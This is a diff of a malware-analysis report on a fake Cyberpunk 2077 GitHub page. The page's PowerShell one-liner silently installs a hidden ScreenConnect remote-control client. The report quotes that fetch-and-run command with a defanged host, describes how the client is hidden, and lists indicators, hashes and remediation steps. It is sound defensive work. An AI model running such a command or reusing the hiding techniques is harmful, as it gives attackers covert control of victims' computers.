@@ -4,99 +4,97 @@ Category: infrastructure-setup-patterns
 Published: 2026-12-11  
 Write-up: https://github.com/scoope3/groundwork/tree/main/cases/github-game-lure-hidden-screenconnect
 
-This GitHub page offered a free copy of Cyberpunk 2077, but the PowerShell line it gives leads to no game. The scripts behind it are written to install a ScreenConnect client without showing it and to hide it from the list of installed programs, and the installer is preset to call a server that has nothing to do with the game.
+A GitHub page offered a free copy of Cyberpunk 2077 with one line to paste into PowerShell. The scripts behind that line do not install the game. They are written to install a ScreenConnect remote-control client without showing it and to hide it from the list of installed programs. The installer is preset to call a server that has nothing to do with the game.
 
-ScreenConnect is a legitimate product that support teams use to reach computers from a distance, and nothing we found suggests that its maker, ConnectWise, did anything wrong. Set up like this, it lets whoever runs that server watch and control the computer whenever it is switched on and online, even when nobody is sitting at it.
+ScreenConnect is a legitimate product that support teams use to reach computers from a distance, and nothing found suggests that its maker, ConnectWise, did anything wrong. Set up like this, it lets whoever runs that server watch and control the computer whenever it is switched on and online, even when nobody is sitting at it.
 
-## What the reader sees
+## The lure
 
-![GitHub repository page offering Cyberpunk 2077 with a Quick Install box that tells the reader to paste a command into PowerShell as administrator](images/65c4ffbd7a84.png)
+![github repository page offering cyberpunk 2077 with a quick install box that tells you to paste a command into powershell as administrator](images/65c4ffbd7a84.png)
 
-*Screenshot\, 2026\-12\-11\. The GitHub page as a reader saw it\. The grey box covers an account name\. The host in the command is shown as it stood on the page\.*
+*The GitHub page on 2026\-12\-11\, with a grey box over an account name and the host in the command shown as it stood on the page*
 
-The page looks like a game download, with the title, the cover picture and a list of system requirements further down. Near the top sits a box headed "Quick Install (PowerShell)" that tells the reader to open PowerShell as administrator and paste this command.
+The page looks like a game download, with the title, the cover picture and a list of system requirements further down. Near the top sits a box headed "Quick Install (PowerShell)" with the instruction to open PowerShell as administrator and paste this command.
 
 ```
 "game";iex (irm cmcfd[.]stream?t=setup)
 ```
 
-The line fetches a script and runs it on the spot, and the reader never sees its contents. The same box says the game will start from the desktop afterwards, yet there it names Animal Crossing New Horizons, so the text was probably reused from another page. A second GitHub page, under the name of a Pokémon game, pointed at the same host and was already gone when we looked.
+The line fetches a script and runs it without showing its contents. The same box says the game will start from the desktop afterwards, yet there it names Animal Crossing New Horizons, so the text was probably reused from another page. A second GitHub page, under the name of a Pokémon game, pointed at the same host and was already gone when it was checked.
 
-## How the attack works
+## The attack
 
-We ran the first script once in our sandbox, which logs any attempt to start another program and does not carry it out. It downloads a much longer second script from the same host and tries to start it. We read the second script without running it. When it runs without administrator rights, it copies itself to a temporary folder and starts again, asking for those rights after every refusal.
+I ran the first script once in my sandbox, which logs any attempt to start another program and does not carry it out. It downloads a much longer second script from the same host and tries to start it, and I read that second script without running it. When it runs without administrator rights, it copies itself to a temporary folder and starts again, asking for those rights after every refusal.
 
 The second script downloads an installer from a different host, `sc[.]cmcfd[.]us`, and runs it silently with the `/qn` option.
 
-![Terminal output of six lines between 3166 and 3231 of the second script](images/b9999249510d.png)
+![terminal output of six lines between 3166 and 3231 of the second script](images/b9999249510d.png)
 
-*Screenshot\. The second script\: the installer\'s address\, where it is saved and the options for a silent installation\. Selected lines\, address defanged\.*
+*Selected lines of the second script\, address defanged\, with the installer\'s address\, where it is saved and the options for a silent installation*
 
 Once its own client is installed, the script looks for other ScreenConnect clients on the computer, stops them and uninstalls them. It recognises its own client by a fixed code, so a company's own support client would be removed along with any other client.
 
-![Terminal output of eight lines between 2622 and 2634 of the second script](images/c7b455829640.png)
+![terminal output of eight lines between 2622 and 2634 of the second script](images/c7b455829640.png)
 
-*Screenshot\. The second script\: clients other than its own are collected for removal\. Selected lines\.*
+*Selected lines of the second script\, where clients other than its own are collected for removal*
 
 The script then sets a registry value on its client's entry that keeps it out of the list of installed programs.
 
-![Terminal output of six lines between 2910 and 2927 of the second script](images/d688a7ca65d4.png)
+![terminal output of six lines between 2910 and 2927 of the second script](images/d688a7ca65d4.png)
 
-*Screenshot\. The second script\: the registry value that hides its own client from the list of installed programs\. Selected lines\.*
+*Selected lines of the second script\, with the registry value that hides its own client from the list of installed programs*
 
 The second script leaves antivirus and firewall settings alone, and the client's own service is the only way it starts with Windows.
 
-## What gets installed
+## The payload
 
-We unpacked the installer on an analysis machine and did not run it.
+I unpacked the installer on an analysis machine and did not run it, and inside is a ScreenConnect client, version 25.2.4.9229. The main programs and two of the libraries carry ConnectWise signatures that were valid when the files were signed, while the other libraries and the setup helpers carry no such signature. No sign was found that the program code had been changed. The installer file that wraps them is unsigned, so those signatures say nothing about who chose its settings. It was not checked whether the signing certificates were revoked later, and the files were not compared with a copy from ConnectWise.
 
-Inside is a ScreenConnect client, version 25.2.4.9229. The main programs and two of the libraries carry ConnectWise signatures that were valid when the files were signed, while the other libraries and the setup helpers carry no such signature. We saw no sign that the program code had been changed. The installer file that wraps them is unsigned, so those signatures say nothing about who chose its settings. We did not check whether the signing certificates were revoked later or compare the files with a copy from ConnectWise.
+![terminal output showing a signing certificate of connectwise\, llc issued by digicert](images/bc89503e73f1.png)
 
-![Terminal output showing a signing certificate of Connectwise\, LLC issued by DigiCert](images/bc89503e73f1.png)
-
-*Screenshot\. The signer of a program inside the installer\, and who issued the certificate\.*
+*The signer of a program inside the installer\, and who issued the certificate*
 
 The client is preset to connect to `relay[.]cmcfd[.]us` on port 8041 and to accept connections when nobody is present.
 
-![Terminal output of the launch parameters in the installer](images/e8621356cb20.png)
+![terminal output of the launch parameters in the installer](images/e8621356cb20.png)
 
-*Screenshot\. The installer\'s settings\: the server the client calls and the port\. Address defanged\, key left out\.*
+*The installer\'s settings with the server the client calls and the port\, address defanged and key left out*
 
 It runs as a Windows service that starts automatically, restarts after its first two failures and also loads in Safe Mode with Networking.
 
-![Terminal output of the service name and start type in the installer](images/bd13672d8446.png)
+![terminal output of the service name and start type in the installer](images/bd13672d8446.png)
 
-*Screenshot\. The installer\'s service entry\: start type 2 means automatic start\.*
+*The installer\'s service entry\, where start type 2 means automatic start*
 
-The settings that would show a remote session are switched off, among them the icon near the clock, the messages shown when someone connects and the banner telling the user that the computer is being controlled. In the program's own defaults these are on unless someone turns them off.
+The settings that would show a remote session are switched off, among them the icon near the clock, the messages shown when someone connects and the banner saying that the computer is being controlled. In the program's own defaults these are on unless someone turns them off.
 
-![Terminal output of fifteen client settings that are all false](images/252e98a38942.png)
+![terminal output of fifteen client settings that are all false](images/252e98a38942.png)
 
-*Screenshot\. The client\'s settings\: icon\, messages and banner are switched off\.*
+*The client\'s settings\, with icon\, messages and banner switched off*
 
-The installer also includes the standard parts that let ScreenConnect work at the Windows sign-in screen, and we saw nothing showing that they are used here to capture passwords.
+The installer also includes the standard parts that let ScreenConnect work at the Windows sign-in screen, and nothing found shows that they are used here to capture passwords.
 
 ## Infrastructure
 
 On 2026-12-11 the three host names used in this attack, `cmcfd[.]stream`, `sc[.]cmcfd[.]us` and `relay[.]cmcfd[.]us`, resolved to the same address, `185.161.209[.]195`. Both domains, `cmcfd[.]stream` and `cmcfd[.]us`, were registered together through Cloudflare's registrar on 2026-12-01 and use the same two Cloudflare name servers. That suggests they were bought in one order, although the records do not show by whom.
 
-The indicator list also holds a second group of hosts, which belongs to a different PowerShell script and not to the ScreenConnect installer. On 2026-12-11 `cmcfd[.]cfd`, which has nearly the same name as the delivery host, served that script to us. We ran it in part in our sandbox and read the rest. It is written to download a password-protected archive and start the program inside. From the parts of that program we read, without running it, we judge it to be a loader that takes orders from a server. We did not contact the main server named in it, `moooooooooooops[.]cv`.
+The indicator list also has a second group of hosts, which belongs to a different PowerShell script and not to the ScreenConnect installer. On 2026-12-11 `cmcfd[.]cfd`, which has nearly the same name as the delivery host, served that script. It ran in part in a sandbox and the rest was read, and it is written to download a password-protected archive and start the program inside. From the parts of that program that were read, without running it, I judge it to be a loader that takes orders from a server. The main server named in it, `moooooooooooops[.]cv`, was not contacted for this case.
 
-Six more hosts, `gitrm[.]sbs`, `gitview[.]sbs`, `viewgit[.]sbs`, `gitsl[.]xyz`, `kernelscv[.]cfd` and `nkrnl[.]cfd`, appear in public urlscan.io scans between 2026-10-18 and 2026-11-30, serving an archive at `/assets/2.zip` from `2.26.150[.]12`, the address that `cmcfd[.]cfd` also used. We did not analyse their archives, and our own requests on 2026-12-12 got no file.
+Six more hosts, `gitrm[.]sbs`, `gitview[.]sbs`, `viewgit[.]sbs`, `gitsl[.]xyz`, `kernelscv[.]cfd` and `nkrnl[.]cfd`, appear in public urlscan.io scans between 2026-10-18 and 2026-11-30, serving an archive at `/assets/2.zip` from `2.26.150[.]12`, the address that `cmcfd[.]cfd` also used. Their archives were not analysed, and requests to the hosts on 2026-12-12 got no file.
 
-Two next-stage hosts of the same group, `shcmd[.]cfd` and `csrwin[.]cfd`, used that address too. On 2026-12-21 our sandbox ran the first script of `shcmd[.]cfd`, which is 675 bytes long and has the SHA-256 `80404bc84994f772361ae12cc6344491080e43e3a89d5185d19174b808df81c1`. It fetches a second script from the same host, and our page on the [encrypted PowerShell kit](../encrypted-powershell-kit/) describes what that script does.
+Two next-stage hosts of the same group, `shcmd[.]cfd` and `csrwin[.]cfd`, used that address too. The first script of `shcmd[.]cfd` ran in a sandbox on 2026-12-21. It is 675 bytes long, has the SHA-256 `80404bc84994f772361ae12cc6344491080e43e3a89d5185d19174b808df81c1` and fetches a second script from the same host, and the page on the [encrypted PowerShell kit](../encrypted-powershell-kit/) describes what that script does.
 
-The hosts on `2.26.150[.]12` were registered through Global Domain Group LLC. `gitrm[.]sbs`, `gitview[.]sbs`, `viewgit[.]sbs` and `gitsl[.]xyz` date from 2026-09-11, `csrwin[.]cfd` from 2026-10-21, `kernelscv[.]cfd` from 2026-10-23, `nkrnl[.]cfd` from 2026-11-18, and `cmcfd[.]cfd` and `shcmd[.]cfd` from 2026-11-30. The server name `moooooooooooops[.]cv` was registered on 2026-11-22.
+The hosts on `2.26.150[.]12` were registered through Global Domain Group LLC. `gitrm[.]sbs`, `gitview[.]sbs`, `viewgit[.]sbs` and `gitsl[.]xyz` date from 2026-09-11, `csrwin[.]cfd` from 2026-10-21, `kernelscv[.]cfd` from 2026-10-23, `nkrnl[.]cfd` from 2026-11-18, and `cmcfd[.]cfd` and `shcmd[.]cfd` from 2026-11-30, while the server name `moooooooooooops[.]cv` was registered on 2026-11-22.
 
-Nothing we found shows that the two groups are run by the same people.
+Nothing found so far shows that the two groups are run by the same people.
 
 ### Reach
 
-We found no figure for how many people opened the page or ran the command. We checked the repository's public counters on GitHub on 2026-12-17 and verified that it had no stars, forks or watchers. GitHub shows page views only to people with write access to a repository, so the counters say nothing about how many people saw it.
+No figure was found for how many people opened the page or ran the command. The repository's public counters on GitHub, checked on 2026-12-17, verify that it had no stars, forks or watchers. GitHub shows page views only to people with write access to a repository, so the counters say nothing about how many people saw it.
 
-## Behavioural indicators
+## Detection
 
-These come from reading the ScreenConnect scripts and the installer, and the second group of hosts is not covered. None of them was observed on a running Windows computer.
+These rows come from reading the ScreenConnect scripts and the installer and don't cover the second group of hosts. None of the rows was observed on a running Windows computer.
 
 | Behaviour | Where to look | What it looks like |
 |---|---|---|
@@ -108,12 +106,12 @@ These come from reading the ScreenConnect scripts and the installer, and the sec
 | New remote-control service | Windows services | `ScreenConnect Client (85bd2f1a18c85ac2)`, automatic start, also runs in Safe Mode with Networking |
 | Outbound remote-control connection | Firewall and DNS logs | `relay[.]cmcfd[.]us`, port 8041, as written in the installer settings; the name resolved to `185.161.209[.]195` on 2026-12-11 |
 
-## What to do
+## Defense
 
 **If you ran the command**
 
 - Take the computer off the network, and assume that someone could see the screen, use the keyboard and copy files from the moment the command ran.
-- From a different device that you trust, change the passwords you used or saved on that computer, starting with e-mail and banking, and sign out every other session. Change your Windows password as well.
+- From a different device that you trust, change the passwords you used or saved on that computer, starting with e-mail and banking, and sign out every other session. You should also change the Windows password of that computer.
 - Reinstalling Windows is safer than removing ScreenConnect alone, because whoever had access could have installed more.
 
 **For defenders**
@@ -124,26 +122,26 @@ These come from reading the ScreenConnect scripts and the installer, and the sec
 - Where ScreenConnect is used for your own support, compare the client code in the service name with your own, and check that your own client is still installed after an incident like this.
 - Treat a page that asks people to paste a command into PowerShell to get a game as a warning sign, and tell users the same.
 
-## How this was found
+## Background
 
-We found this page on 2026-12-11 and read its scripts and installer ourselves. Both the account's page and the repository date from 2026-12-05.
+I found this page on 2026-12-11 and read its scripts and installer myself. Both the account's page and the repository date from 2026-12-05.
 
-## Limits
+## Unknowns
 
-We downloaded the ScreenConnect scripts and the installer from `cmcfd[.]stream` and `sc[.]cmcfd[.]us` and did not contact the remote-control service on `relay[.]cmcfd[.]us`, port 8041. For the second group we read the scripts and part of the program they start, and we did not analyse the archives of the six other hosts or of `shcmd[.]cfd`. We cannot say who runs these hosts, what they did on any computer that ran the command or how many people ran it.
+The ScreenConnect scripts and the installer were downloaded from `cmcfd[.]stream` and `sc[.]cmcfd[.]us`, and the remote-control service on `relay[.]cmcfd[.]us`, port 8041, was not contacted. For the second group, the scripts and part of the program they start were read, and the archives of the six other hosts and of `shcmd[.]cfd` were not analysed. It is not known who runs these hosts, what they did on any computer that ran the command or how many people ran it.
 
-## Reading the indicators
+## Notes
 
-- Each host is listed by its role. In the ScreenConnect attack, the delivery host is named in the README command, the installer download host in the second script and the remote-access server in the installer's settings.
+- Each host is listed by its role, and in the ScreenConnect attack the README command names the delivery host, the second script names the installer download host and the installer's settings name the remote-access server.
 - The other hosts belong to the second group described under Infrastructure. Where their rows say first-stage script or next stage, they mean the scripts and archives described there.
 - The address `2.26.150[.]12` has a row of its own because a public scan of it holds the same page as hosts in that group.
 - Four of the listed files come from the ScreenConnect attack. They are the first script, the second script both as downloaded and as written to disk in the sandbox, and the installer. On a real Windows computer the hash of the script on disk may differ.
 - The file whose hash begins with `80404bc8` is the first script of `shcmd[.]cfd`, a host of the second group.
-- The installer had the same hash in both of our downloads, but the server may build a new one for each download, so a different hash does not rule it out.
+- The installer had the same hash in both downloads, but the server may build a new one for each download, so a different hash does not rule it out.
 
 ## Indicators
 
-15 indicators, listed in [indicators.csv](indicators.csv).
+You can find all 15 indicators for this case in [indicators.csv](indicators.csv).
 
 | Role | Count |
 | --- | --- |
